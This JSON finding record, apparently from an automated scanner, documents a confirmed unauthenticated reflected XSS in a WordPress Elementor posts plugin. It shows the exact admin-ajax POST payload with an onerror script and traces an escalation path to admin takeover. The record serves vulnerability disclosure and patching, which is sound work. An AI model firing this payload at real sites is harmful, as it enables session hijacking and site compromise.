@@ -1,0 +1,77 @@
+{
+  "id": "b304ccec6d51a632",
+  "target": "blog-posts-and-category-for-elementor",
+  "version": "2.1.0",
+  "vuln_class": "xss",
+  "finding": "XSS via echo $read_more_text (also $columns_per_row line 1, $settings['title_text_align'] line 19) unescaped into text/html admin-ajax response",
+  "status": "Confirmed",
+  "verdict": "confirmed",
+  "confidence": "high",
+  "severity_hint": "medium",
+  "file": "templates/style-2/template.php",
+  "line": 29,
+  "code": "<a class=\"pd_pcf_readmore_link\" href=\"...\"><?php echo $read_more_text; ?></a>",
+  "source": "$_POST['args']['read_more_text'|'columns_per_row'|'title_text_align'] via wp_ajax_nopriv_load_posts (class-ajax.php:19)",
+  "sink": "echo $read_more_text (also $columns_per_row line 1, $settings['title_text_align'] line 19) unescaped into text/html admin-ajax response",
+  "guards": [],
+  "engines": [
+    "engine1",
+    "engine3"
+  ],
+  "agreement": true,
+  "rationale": "Unauthenticated reflected XSS. wp_ajax_nopriv_load_posts (class-ajax.php:15) is registered unconditionally (bootstrap require_once at post-and-category-filter-for-elementor.php:67, no Elementor/is_admin gate). load_posts() reads $_POST['args'] and, for template_style=style-2, require()s templates/style-2/template.php inside the WP_Query loop, which echoes attacker-controlled read_more_text (line 29, HTML text context), columns_per_row (line 1, class attr) and title_text_align (line 19, style attr) with NO escaping. Response is Content-Type text/html, so a top-level auto-POST form navigation renders the payload in the site origin. Needs >=1 published post (true on ~all live sites). WP magic-quote slashing does not neutralise the HTML-text payload (<img src=x onerror=...> needs no quotes).",
+  "diff": "",
+  "verification": [
+    {
+      "verdict": "confirmed",
+      "method": "engine3 dynamic + escalation/chain",
+      "evidence": "Cookie-less (unauthenticated) POST to /wp-admin/admin-ajax.php action=load_posts with args[template_style]=style-2&args[post_types]=post&args[posts_per_page]=1&args[display_read_more]=yes&args[read_more_text]=<img src=x onerror=alert(document.domain)>RT_XSS_MARKER returned HTTP 200, Content-Type: text/html; charset=UTF-8, body contained verbatim: <a class=\"pd_pcf_readmore_link\" href=\"...\"><img src=x onerror=alert(document.domain)>RT_XSS_MARKER</a> — payload reflected unescaped in HTML text context. title_text_align also reflected into the h2 style attribute. Executes on top-level form-navigation delivery in the site origin. No auth, no nonce.",
+      "escalation_attempted": "Chained per §I: (1) Reflected XSS delivered to a logged-in administrator (auto-POST form) runs in the admin's session and can perform any nonce-protected admin action. (2) Concrete in-plugin persistence sink identified in code: pd_pcf_display_custom_css (post-and-category-filter-for-elementor.php:97-107) echoes get_option('pd_pcf_custom_css') RAW inside a <style> on wp_footer of every page; that option is written from the plugin's manage_options admin page, so an admin-context XSS -> option write -> site-wide stored script persistence. This escalation path was traced in source but NOT dynamically demonstrated (would require simulating an admin session + the option-write endpoint), so the claimed severity is kept at the unauthenticated-reflected-XSS baseline, not raised for the theoretical takeover chain.",
+      "payload": "action=load_posts&args[template_style]=style-2&args[read_more_text]=<img src=x onerror=alert(document.domain)>"
+    }
+  ],
+  "dynamic": {
+    "verdict": "confirmed",
+    "method": "engine3 dynamic + escalation/chain",
+    "evidence": "Cookie-less (unauthenticated) POST to /wp-admin/admin-ajax.php action=load_posts with args[template_style]=style-2&args[post_types]=post&args[posts_per_page]=1&args[display_read_more]=yes&args[read_more_text]=<img src=x onerror=alert(document.domain)>RT_XSS_MARKER returned HTTP 200, Content-Type: text/html; charset=UTF-8, body contained verbatim: <a class=\"pd_pcf_readmore_link\" href=\"...\"><img src=x onerror=alert(document.domain)>RT_XSS_MARKER</a> — payload reflected unescaped in HTML text context. title_text_align also reflected into the h2 style attribute. Executes on top-level form-navigation delivery in the site origin. No auth, no nonce.",
+    "escalation_attempted": "Chained per §I: (1) Reflected XSS delivered to a logged-in administrator (auto-POST form) runs in the admin's session and can perform any nonce-protected admin action. (2) Concrete in-plugin persistence sink identified in code: pd_pcf_display_custom_css (post-and-category-filter-for-elementor.php:97-107) echoes get_option('pd_pcf_custom_css') RAW inside a <style> on wp_footer of every page; that option is written from the plugin's manage_options admin page, so an admin-context XSS -> option write -> site-wide stored script persistence. This escalation path was traced in source but NOT dynamically demonstrated (would require simulating an admin session + the option-write endpoint), so the claimed severity is kept at the unauthenticated-reflected-XSS baseline, not raised for the theoretical takeover chain.",
+    "payload": "action=load_posts&args[template_style]=style-2&args[read_more_text]=<img src=x onerror=alert(document.domain)>"
+  },
+  "patch": "esc_html( EXPR )   /* or esc_attr / wp_kses_post depending on context */",
+  "rule_id": "manual-engine1",
+  "wordpress": "",
+  "php": "",
+  "docker_image": "",
+  "plugin_sha256": "",
+  "os": "",
+  "first_seen": "2026-08-20T05:58:39.824938+00:00",
+  "updated_at": "2026-08-20T06:07:09.612716+00:00",
+  "attempts": 2,
+  "history": [
+    {
+      "at": "2026-08-20T05:58:39.845097+00:00",
+      "engine": "dynamic",
+      "verdict": "confirmed",
+      "evidence": "Cookie-less (unauthenticated) POST to /wp-admin/admin-ajax.php action=load_posts with args[template_style]=style-2&args[post_types]=post&args[posts_per_page]=1&args[display_read_more]=yes&args[read_more_text]=<img src=x onerror=alert(document.domain)>RT_XSS_MARKER returned HTTP 200, Content-Type: text/html; charset=UTF-8, body contained verbatim: <a class=\"pd_pcf_readmore_link\" href=\"...\"><img src=x onerror=alert(document.domain)>RT_XSS_MARKER</a> — payload reflected unescaped in HTML text context. title_text_align also reflected into the h2 style attribute. Executes on top-level form-navigation delivery in the site origin. No auth, no nonce."
+    },
+    {
+      "at": "2026-08-20T06:07:09.612733+00:00",
+      "engine": "engine6-cve",
+      "verdict": "incomplete_fix",
+      "evidence": "Diffed 2.0.1 vs 2.1.0 (the version Patchstack lists as the fix for CVE-2025-22648, a Contributor XSS). The 2.1.0 fix added esc_html/esc_attr ONLY to templates/style-1/template.php (read_more_text -> esc_html, columns_per_row -> esc_attr). The IDENTICAL sinks in templates/style-2/template.php were left raw: echo pd-pcf-col-.columns_per_row (line1), echo settings[title_text_align] (line19), echo read_more_text (line29). class-ajax.php is byte-identical between 2.0.1 and 2.1.0 and still registers wp_ajax_nopriv_load_posts. Dynamically confirmed on 2.1.0: cookie-less POST action=load_posts&args[template_style]=style-2&args[read_more_text]=<img onerror> reflects unescaped in a text/html response. So the fix is INCOMPLETE (style-2 path untouched) and the residual path is UNAUTHENTICATED, more severe than the Contributor-rated original."
+    }
+  ],
+  "dynamic_verdict": "confirmed",
+  "cve_due_diligence": {
+    "checked_at": "2026-08-20T06:07:09.612667+00:00",
+    "sources": [
+      "nvd"
+    ],
+    "verdict": "incomplete_fix",
+    "depth": "source",
+    "cve": "CVE-2025-22648",
+    "evidence": "Diffed 2.0.1 vs 2.1.0 (the version Patchstack lists as the fix for CVE-2025-22648, a Contributor XSS). The 2.1.0 fix added esc_html/esc_attr ONLY to templates/style-1/template.php (read_more_text -> esc_html, columns_per_row -> esc_attr). The IDENTICAL sinks in templates/style-2/template.php were left raw: echo pd-pcf-col-.columns_per_row (line1), echo settings[title_text_align] (line19), echo read_more_text (line29). class-ajax.php is byte-identical between 2.0.1 and 2.1.0 and still registers wp_ajax_nopriv_load_posts. Dynamically confirmed on 2.1.0: cookie-less POST action=load_posts&args[template_style]=style-2&args[read_more_text]=<img onerror> reflects unescaped in a text/html response. So the fix is INCOMPLETE (style-2 path untouched) and the residual path is UNAUTHENTICATED, more severe than the Contributor-rated original.",
+    "candidates": []
+  },
+  "cve_relationship": "incomplete-fix CVE-2025-22648"
+}
